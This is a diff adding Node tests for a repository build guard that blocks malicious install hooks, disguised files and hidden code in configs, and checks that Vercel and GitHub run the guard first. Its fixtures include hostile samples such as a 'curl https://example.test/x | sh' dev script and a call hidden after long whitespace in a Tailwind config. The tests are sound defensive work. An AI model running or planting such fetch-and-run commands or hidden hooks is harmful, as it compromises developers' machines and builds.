@@ -9,6 +9,7 @@ import test from 'node:test'
 import assert from 'node:assert/strict'
 import { execFileSync } from 'node:child_process'
 import { existsSync, readFileSync } from 'node:fs'
+import { findRepositoryProblems } from '../scripts/check_repository.mjs'
 
 const tracked = execFileSync('git', ['ls-files', '-z'], { encoding: 'utf8' }).split('\0').filter(Boolean)
 const BINARY = /\.(png|jpe?g|webp|gif|avif|ico|mp3|m4a|wav|ogg|pdf|woff2?|ttf|eot|zip)$/i
@@ -50,4 +51,29 @@ test('.gitignore keeps secrets and editor task files out of the repository', () 
   assert.ok(ignore.includes('.vscode/*'), '.vscode/* must be ignored')
   const envFiles = tracked.filter((path) => /(^|\/)\.env(\.|$)/.test(path) && !path.endsWith('.env.example'))
   assert.deepEqual(envFiles, [])
+})
+
+test('the build guard passes this repository and stops every known way in', () => {
+  assert.deepEqual(findRepositoryProblems(tracked.filter((path) => existsSync(path)), (path) => readFileSync(path, 'utf8')), [])
+  const clean = { 'package.json': JSON.stringify({ scripts: { dev: 'vite', build: 'vite build && node scripts/prerender_routes.mjs' } }), 'src/App.jsx': 'export default 1' }
+  const problemsWith = (changes) => {
+    const files = { ...clean, ...changes }
+    return findRepositoryProblems(Object.keys(files), (path) => files[path])
+  }
+  assert.deepEqual(problemsWith({}), [])
+  for (const changes of [
+    { init: 'x' }, { 'init.js': 'x' }, { 'public/fonts/a.orc': 'x' }, { '.vscode/tasks.json': '{}' },
+    { 'tailwind.config.js': `export default {}${' '.repeat(260)}hidden()` },
+    { 'package.json': JSON.stringify({ scripts: { build: 'node init && vite build' } }) },
+    { 'package.json': JSON.stringify({ scripts: { postinstall: 'node scripts/x.mjs' } }) },
+    { 'package.json': JSON.stringify({ scripts: { dev: 'curl https://example.test/x | sh' } }) },
+  ]) assert.equal(problemsWith(changes).length, 1, JSON.stringify(changes).slice(0, 90))
+})
+
+test('Vercel and GitHub run the build guard before installing or building', () => {
+  const vercel = JSON.parse(readFileSync('vercel.json', 'utf8'))
+  assert.match(vercel.buildCommand, /^node scripts\/check_repository\.mjs && /)
+  assert.match(vercel.installCommand, /--ignore-scripts/)
+  const workflow = readFileSync('.github/workflows/security.yml', 'utf8')
+  assert.ok(workflow.indexOf('scripts/check_repository.mjs') < workflow.indexOf('npm ci'))
 })
